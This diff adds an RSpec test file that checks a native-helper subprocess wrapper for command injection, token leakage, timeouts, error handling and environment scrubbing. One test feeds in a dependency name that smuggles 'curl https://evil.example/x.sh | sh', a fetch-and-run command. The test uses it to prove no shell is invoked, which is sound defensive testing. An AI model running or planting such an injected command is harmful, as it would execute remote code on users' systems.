@@ -1,0 +1,75 @@
+# frozen_string_literal: true
+
+require_relative "native_helpers"
+require_relative "fake_spawner"
+
+RSpec.describe "NativeHelpers review" do
+  let(:token) { "npm_SECRET123" }
+  let(:args) { { dependency_name: "lodash", registry_url: "https://registry.npmjs.org", auth_token: token } }
+  let(:ok) { '{"result":"4.17.21"}' }
+
+  def run(spawner, args: self.args)
+    NativeHelpers.run(function: "latest_version", args: args, spawner: spawner)
+  end
+
+  it "1. never hands a repo-controlled name to a shell" do
+    spawner = FakeSpawner.new(stdout: ok)
+
+    run(spawner, args: args.merge(dependency_name: "lodash; curl https://evil.example/x.sh | sh"))
+
+    expect(spawner.last.shell).to be(false)
+    expect(spawner.last.argv.join(" ")).not_to include("curl")
+  end
+
+  it "2. keeps the registry token off the command line and out of error messages" do
+    spawner = FakeSpawner.new(stdout: '{"error":"401 Unauthorized"}', exitstatus: 1)
+
+    expect { run(spawner) }.to raise_error(NativeHelpers::HelperSubprocessFailed) { |e| expect(e.message).not_to include(token) }
+    expect(spawner.last.argv.join(" ")).not_to include(token)
+  end
+
+  it "3. kills a helper that hangs and reports it as a helper failure" do
+    spawner = FakeSpawner.new(hang: true)
+
+    expect { run(spawner) }.to raise_error(NativeHelpers::HelperSubprocessFailed)
+    expect(spawner.last.timeout).to be_a(Numeric).and be_positive
+  end
+
+  it "4a. reads the result when the helper prints warnings before the JSON" do
+    spawner = FakeSpawner.new(stdout: "npm WARN deprecated inflight@1.0.6\n#{ok}\n")
+
+    expect(run(spawner)).to eq("4.17.21")
+  end
+
+  it "4b. surfaces the helper's error class and message" do
+    payload = '{"error":"404 Not Found - GET https://registry.npmjs.org/nope","error_class":"E404"}'
+    spawner = FakeSpawner.new(stdout: payload, exitstatus: 1)
+
+    expect { run(spawner) }.to raise_error(NativeHelpers::HelperSubprocessFailed) { |e|
+      expect(e.error_class).to eq("E404")
+      expect(e.message).to include("404 Not Found")
+    }
+  end
+
+  it "5. keeps stderr when the helper dies without JSON" do
+    spawner = FakeSpawner.new(stdout: "", stderr: "FATAL ERROR: Reached heap limit Allocation failed", exitstatus: 134)
+
+    expect { run(spawner) }.to raise_error(NativeHelpers::HelperSubprocessFailed) { |e|
+      expect(e.error_context[:stderr]).to include("Reached heap limit")
+    }
+  end
+
+  it "6. does not leak unrelated secrets from the parent environment" do
+    previous = ENV.fetch("GITHUB_TOKEN", nil)
+    ENV["GITHUB_TOKEN"] = "ghp_parent_secret"
+    spawner = FakeSpawner.new(stdout: ok)
+
+    run(spawner)
+
+    # Assert on booleans so a failure never prints the parent environment.
+    expect(spawner.last.env.key?("GITHUB_TOKEN")).to be(false)
+    expect(spawner.last.env.key?("PATH")).to be(true)
+  ensure
+    previous.nil? ? ENV.delete("GITHUB_TOKEN") : ENV["GITHUB_TOKEN"] = previous
+  end
+end
